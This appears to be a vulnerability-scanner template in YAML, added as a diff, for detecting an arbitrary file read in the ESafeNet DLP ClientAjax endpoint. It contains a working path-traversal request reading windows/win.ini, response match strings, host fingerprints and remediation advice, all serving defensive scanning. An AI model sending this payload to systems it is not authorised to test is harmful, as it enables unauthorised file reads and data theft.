@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0096
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /CDGServer3/ClientAjax
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: command=downclientpak&InstallationPack=../../../../../../../../../../windows/win.ini&forward=index.jsp
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      for 16-bit app support
+      [fonts]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - esafenet
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 亿赛通-数据泄露防护(DLP)ClientAjax接口存在任意文件读取漏洞
+    Description: |-
+      亿赛通-数据泄露防护是一款专门防止您的私人数据资产在分享、存储过程中，被他人非法窃取或使用的安全产品。亿赛通-数据泄露防护(DLP)ClientAjax接口存在任意文件读取漏洞。
+      请求体里带路径穿越且指向 `windows/win.ini`，响应出现其内容特征（`for 16-bit app support`、`[fonts]`）即判定。
+      只读不写、无副作用；目标做路径规范化/WAF 拦截时不命中。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：body="CDGServer3" || title="电子文档安全管理系统" || cert="esafenet" || body="/help/getEditionInfo.jsp"||body="/CDGServer3/index.j
+  en:
+    Name: ESafeNet Data Loss Prevention (DLP) ClientAjax Arbitrary File Read Vulnerability
+    Description: |-
+      ESafeNet Data Loss Prevention is a security product specifically designed to prevent your private data assets from being illegally stolen or used by others during sharing and storage. The ClientAjax endpoint of ESafeNet Data Loss Prevention (DLP) has an arbitrary file read vulnerability.
+      The request body carries path traversal pointing to `windows/win.ini`; it is judged when the response shows its content signatures (`for 16-bit app support`, `[fonts]`).
+      Read-only, no writes, no side effects; will not match if the target normalizes paths or a WAF blocks the request.
+    Solution: Validate the file path parameter against a whitelist and normalize it (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: body="CDGServer3" || title="电子文档安全管理系统" || cert="esafenet" || body="/help/getEditionInfo.jsp"||body="/CDGServer3/index.j'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
